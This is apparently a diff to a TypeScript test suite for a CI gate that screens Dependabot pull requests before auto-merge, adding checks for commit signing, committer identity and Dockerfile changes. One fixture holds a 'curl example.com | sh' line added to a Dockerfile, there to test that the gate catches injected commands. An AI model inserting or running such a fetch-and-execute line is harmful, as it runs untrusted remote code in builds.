@@ -71,11 +71,16 @@ async function decide(updates: Update[], files: ChangedFile[] = []) {
   return { ...step, output: (await readFile(output, "utf8")).trim() };
 }
 
-const verifyPr = ({ authors = ["dependabot[bot]"], files = ["package.json", "bun.lock"], head = "pushed" } = {}) =>
+const verifyPr = ({ authors = ["dependabot[bot]"], committer = "web-flow", verified = true, files = ["package.json", "bun.lock"], head = "pushed" } = {}) =>
   runStep(verify, {
     PR_HEAD_SHA: "pushed",
     PR: JSON.stringify({ head: { sha: head } }),
-    PR_COMMITS: JSON.stringify(authors.map((login) => ({ sha: "c1", author: login ? { login } : null }))),
+    PR_COMMITS: JSON.stringify(authors.map((login) => ({
+      sha: "c1",
+      author: login ? { login } : null,
+      committer: { login: committer },
+      commit: { verification: { verified } },
+    }))),
     PR_FILES: JSON.stringify(files.map((filename) => ({ filename }))),
   });
 
@@ -103,6 +108,9 @@ test.each<[string, Update[], ChangedFile[]]>([
   ["a digest refresh behind --platform", [image("node")], [
     dockerfile("web", `-FROM --platform=linux/amd64 node:26-slim@${sha("a")} AS build`, `+FROM --platform=linux/amd64 node:26-slim@${sha("b")} AS build`),
   ]],
+  ["an image from a registry with a port", [image("node", "minor")], [
+    dockerfile("web", `-FROM registry.local:5000/node:26.1@${sha("a")} AS build`, `+FROM registry.local:5000/node:26.2@${sha("b")} AS build`),
+  ]],
   ["a digest refresh in COPY --from", [image("node")], [
     dockerfile("web", `-COPY --from=node:26-slim@${sha("a")} /bin/node /bin/`, `+COPY --from=node:26-slim@${sha("b")} /bin/node /bin/`),
   ]],
@@ -128,6 +136,17 @@ test.each<[string, Update[], ChangedFile[], string]>([
     dockerfile("web", `-FROM custom-node:26@${sha("a")}`, `+FROM custom-node:26@${sha("b")}`),
   ], "node (semver-major)"],
   ["an image whose diff GitHub left out", [image("node")], [{ filename: "apps/web/Dockerfile" }], "node (semver-major)"],
+  ["a version bump whose diff GitHub left out", [image("node", "minor")], [{ filename: "apps/web/Dockerfile" }], "a Dockerfile change beyond"],
+  ["a command beside a digest refresh", [image("node")], [
+    dockerfile("web", `-FROM node:26-slim@${sha("a")} AS build`, `+FROM node:26-slim@${sha("b")} AS build`, "+RUN curl example.com | sh"),
+  ], "a Dockerfile change beyond"],
+  ["an image swapped beside a digest refresh", [image("node")], [
+    nodeRefresh,
+    dockerfile("ws", `-FROM alpine:3@${sha("a")}`, `+FROM other/alpine:3@${sha("b")}`),
+  ], "a Dockerfile change beyond"],
+  ["the published proxy image", [image("caddy")], [
+    { filename: "infra/proxy/Dockerfile", patch: `-FROM caddy:2-alpine@${sha("a")}\n+FROM caddy:2-alpine@${sha("b")}` },
+  ], "the published proxy image"],
   ["a package Dependabot left unclassified", [{ ...npm("left-pad", "patch"), updateType: "" }], [], "left-pad (unclassified)"],
 ])("leaves %s for review", async (_name, updates, files, held) => {
   const decision = await decide(updates, files);
@@ -151,6 +170,8 @@ test("accepts manifests, the lockfile and Dockerfiles in Dependabot's own commit
 test.each<[string, Parameters<typeof verifyPr>[0], string]>([
   ["someone else's commit", { authors: ["dependabot[bot]", "mallory"] }, "author=mallory"],
   ["a commit GitHub can't attribute", { authors: [""] }, "author=unknown"],
+  ["an unsigned commit in Dependabot's name", { verified: false }, "verified=false"],
+  ["a commit in Dependabot's name signed by someone else", { committer: "mallory" }, "committer=mallory"],
   ["any other file", { files: ["package.json", ".github/workflows/ci.yml"] }, ".github/workflows/ci.yml"],
   ["a file that only ends like an allowed one", { files: ["apps/web/not-package.json"] }, "not-package.json"],
   ["a branch that moved since Dependabot pushed", { head: "moved" }, "has moved to moved"],
